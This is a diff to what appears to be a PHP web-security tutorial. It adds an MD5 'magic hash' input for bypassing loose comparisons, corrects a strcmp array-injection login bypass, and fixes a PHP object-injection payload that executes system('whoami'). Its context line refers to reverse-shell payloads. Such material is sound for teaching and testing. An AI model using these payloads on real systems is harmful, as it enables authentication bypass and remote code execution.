@@ -168,6 +168,7 @@ Below is a table of such hashes discovered so far:
 | md2	    | 32	  | 505144726	            | 0e015339760548602306096794382326	        | WhiteHat Security, Inc. |
 | md4	    | 32	  | 48291204	            | 0e266546927425668450445617970135	        | WhiteHat Security, Inc. |
 | md5	    | 32	  | 240610708	            | 0e462097431906509019562988736854	        | Michal Spacek           |
+| md5	    | 32	  | QNKCDZO	            | 0e830400451993494058024219903391          | -                       |
 | sha1	    | 40	  | 10932435112	            | 0e07766915004133176347055865026311692244  | Independently found by Michael A. Cleverly & Michele Spagnuolo & Rogdham |
 | sha224    | 56	  | –	                    | –                                         | –                       |
 | sha256    | 64	  | –	                    | –                                         | –                       |
@@ -197,7 +198,7 @@ But what happens if we use the following code to check for a password?
 ?>
 ```  
   
-We could provide an array in the POST parameter instead of a string (`?password=[]`), resulting in PHP throwing a warning:  
+We could provide an array in the POST parameter instead of a string (`password[]=x`), resulting in PHP throwing a warning:  
   
 `Warning: strcmp() expects parameter 2 to be string, array given in http://example.com/index.php on line 5`  
   
@@ -278,7 +279,7 @@ Payload:
 a:2:{i:0;s:4:"XVWA";i:1;s:33:"Xtreme Vulnerable Web Application";}
 
 # Command execution
-string(68) "O:18:"PHPObjectInjection":1:{s:6:"inject";s:17:"system('whoami');";}"
+O:18:"PHPObjectInjection":1:{s:6:"inject";s:17:"system('whoami');";}
 ```  
   
 This vulnerability is **extremely dangerous**, as it could also lead to an **RCE (Remote Code Execution)** exploit. An attacker could use a payload which downloads a script and starts a reverse shell connected to the web server. The payload could look like this:  
